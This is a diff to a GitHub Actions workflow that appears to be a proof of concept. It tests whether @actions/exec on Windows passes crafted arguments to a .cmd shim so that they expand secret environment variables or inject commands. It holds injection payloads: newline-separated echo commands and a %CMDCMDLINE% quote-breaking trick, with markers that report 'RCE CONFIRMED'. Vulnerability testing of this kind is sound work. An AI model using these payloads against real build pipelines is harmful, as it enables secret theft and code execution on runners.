@@ -12,35 +12,33 @@ jobs:
         run: |
           npm init -y | Out-Null
           npm install "@actions/exec@3.0.0" --no-fund --no-audit | Out-Null
-          node --version
-          npm ls "@actions/exec"
       - name: write evil.cmd and test.mjs
         shell: pwsh
         run: |
           [IO.File]::WriteAllText("$PWD\evil.cmd", "@echo off`r`necho RECEIVED:%*>received.txt`r`nexit /b 0`r`n")
           $js = @'
           import { exec } from '@actions/exec';
-          import { spawnSync } from 'node:child_process';
           import fs from 'node:fs';
           import path from 'node:path';
           const shim = path.resolve('evil.cmd');
           const SECRET = 'S3cr3t-T0ken-12345';
-          function check(tag){
-            const got = fs.existsSync('received.txt') ? fs.readFileSync('received.txt','utf8') : '(no received.txt)';
-            console.log('[' + tag + '] received.txt: ' + got.trim().split(SECRET).join('<SECRET-VALUE>'));
-            console.log('[' + tag + '] expansion: ' + (got.includes(SECRET) ? 'CONFIRMED' : 'no'));
-            fs.rmSync('received.txt', { force: true });
+          async function run(tag, arg) {
+            for (const f of ['received.txt','pwned.txt','pwned2.txt','pwned3.txt']) fs.rmSync(f, { force: true });
+            try { await exec(shim, [arg]); } catch (e) { console.log(tag + ' threw: ' + e.message); }
+            const got = fs.existsSync('received.txt') ? fs.readFileSync('received.txt','utf8').trim().split(SECRET).join('<SECRET>') : '(none)';
+            console.log('[' + tag + '] arg=' + JSON.stringify(arg));
+            console.log('[' + tag + '] received: ' + got);
+            for (const f of ['pwned.txt','pwned2.txt','pwned3.txt']) if (fs.existsSync(f)) console.log('[' + tag + '] MARKER ' + f + ' CREATED - RCE CONFIRMED');
+            console.log('[' + tag + '] ---');
           }
-          try { await exec(shim, ['%MY_SECRET%']); } catch (e) { console.log('T1 threw:', e.message); }
-          check('T1 exec(%MY_SECRET%)');
-          try { await exec(shim, ['safe\n echo PWNED> pwned.txt']); } catch (e) { console.log('T2 threw:', e.message); }
-          console.log('[T2 exec(newline)] pwned.txt: ' + (fs.existsSync('pwned.txt') ? 'CONFIRMED-INJECTION' : 'blocked'));
-          const r3 = spawnSync(shim, ['%MY_SECRET%']);
-          console.log('[T3 spawn default] error: ' + (r3.error ? r3.error.message : 'none'));
-          check('T3 spawn default');
-          const r4 = spawnSync(shim, ['%MY_SECRET%'], { windowsVerbatimArguments: true });
-          console.log('[T4 spawn verbatim] error: ' + (r4.error ? r4.error.message : 'none'));
-          check('T4 spawn verbatim');
+          // T1 baseline: % expansion
+          await run('T1-expansion', '%MY_SECRET%');
+          // T2: no-space newline arg (quoting not triggered -> raw newline into cmd line?)
+          await run('T2-nospace-newline', 'x\necho PWNED>pwned.txt');
+          // T3: %CMDCMDLINE:~-1% materializes a quote to break quoting, then inject
+          await run('T3-cmdcmdline', '%CMDCMDLINE:~-1%&echo PWNED2>pwned2.txt&rem%CMDCMDLINE:~-1%');
+          // T4: newline + % expansion combined, no space first token
+          await run('T4-newline-nospace2', 'safe\necho%MY_SECRET%>pwned3.txt');
           '@
           [IO.File]::WriteAllText("$PWD\test.mjs", $js)
       - name: run tests
@@ -50,4 +48,5 @@ jobs:
         if: always()
         shell: pwsh
         run: |
-          if (Test-Path pwned.txt) { "FINAL: command injection CONFIRMED (pwned.txt exists)" } else { "FINAL: injection blocked" }
+          $m = @('pwned.txt','pwned2.txt','pwned3.txt') | Where-Object { Test-Path $_ }
+          if ($m) { "FINAL: RCE CONFIRMED via " + ($m -join ', ') } else { "FINAL: no RCE marker (expansion-only)" }
